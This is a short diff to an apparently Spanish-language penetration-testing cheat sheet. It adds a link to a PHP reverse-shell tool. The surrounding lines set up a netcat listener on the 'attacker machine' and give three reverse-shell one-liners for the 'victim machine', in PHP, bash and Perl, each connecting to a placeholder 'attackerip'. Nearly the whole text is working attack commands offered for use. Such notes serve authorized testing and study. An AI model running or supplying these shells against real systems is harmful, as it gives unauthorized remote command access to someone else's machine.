@@ -101,7 +101,7 @@ Maquina atacante:
 ` nc -vlp 8080`
 
 Maquina victima
-
+        (php-reverse-shell)[http://pentestmonkey.net/tools/web-shells/php-reverse-shell]
 	php -r '$sock=fsockopen("attackerip",8080);exec("/bin/sh -i <&3 >&3 2>&3");'`
 	bash -i >& /dev/tcp/attackerip/8080 0>&1`
 	perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"attackerip:443");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'
